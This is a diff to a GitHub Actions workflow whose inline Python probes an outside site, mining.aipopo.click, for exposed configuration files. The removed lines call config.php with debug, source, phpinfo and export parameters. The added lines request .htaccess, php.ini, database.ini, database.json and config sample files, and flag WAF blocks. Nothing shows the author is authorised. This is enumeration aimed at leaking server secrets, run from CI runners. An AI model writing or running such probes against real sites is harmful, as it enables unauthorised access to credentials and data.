@@ -5,11 +5,11 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     steps:
-      - name: cfgparams
+      - name: cfgfiles
         run: |
           python3 - <<'PY'
           import requests
-          B='https://mining.aipopo.click/backend/config/config.php'
-          for q in [{},{'debug':'1'},{'source':'1'},{'phpinfo':'1'},{'test':'1'},{'export':'1'},{'raw':'1'},{'json':'1'},{'show':'1'}]:
-            r=requests.get(B,params=q,timeout=10); print('CP',q,r.status_code,len(r.content),repr(r.text[:240]),flush=True)
+          B='https://mining.aipopo.click/backend/config/'; ps=['.user.ini','.htaccess','php.ini','web.config','nginx.conf','composer.json','composer.lock','README.md','readme.txt','config.ini','config.yaml','config.yml','database.ini','database.json','config.php.default','config.php.sample','config.sample.php','config.dist.php']
+          for p in ps:
+            r=requests.get(B+p,timeout=10); print('CF',p,r.status_code,len(r.content),'SPA' if 'CryptoMine' in r.text else ('WAF' if '网站防火墙' in r.text else repr(r.text[:140])),flush=True)
           PY
